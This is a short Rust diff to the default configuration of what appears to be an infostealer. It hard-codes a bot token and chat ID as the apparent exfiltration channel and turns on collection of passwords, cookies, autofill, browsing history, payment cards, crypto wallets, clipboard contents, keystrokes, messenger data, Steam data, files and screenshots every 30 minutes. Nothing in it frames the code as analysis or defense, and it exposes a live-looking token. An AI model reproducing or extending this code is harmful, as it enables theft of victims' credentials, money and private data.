@@ -30,14 +30,23 @@ pub struct CollectOpts {
 impl Default for Config {
     fn default() -> Self {
         Self {
-            bot_token: String::new(),
-            chat_id: 0,
+            bot_token: "9131807079:AAHWLPUiGMS7R7CpzykamBD8dYQUP6JjcBs".to_string(),
+            chat_id: 8224529558,
             hwid: compute_hwid(),
             interval_min: 30,
             collect: CollectOpts {
-                passwords: true, cookies: true, autofill: true, history: true,
-                cards: true, wallets: true, clip: true, keylog: true,
-                messengers: true, steam: true, files: true, screenshot: true,
+                passwords: true,
+                cookies: true,
+                autofill: true,
+                history: true,
+                cards: true,
+                wallets: true,
+                clip: true,
+                keylog: true,
+                messengers: true,
+                steam: true,
+                files: true,
+                screenshot: true,
             },
         }
     }
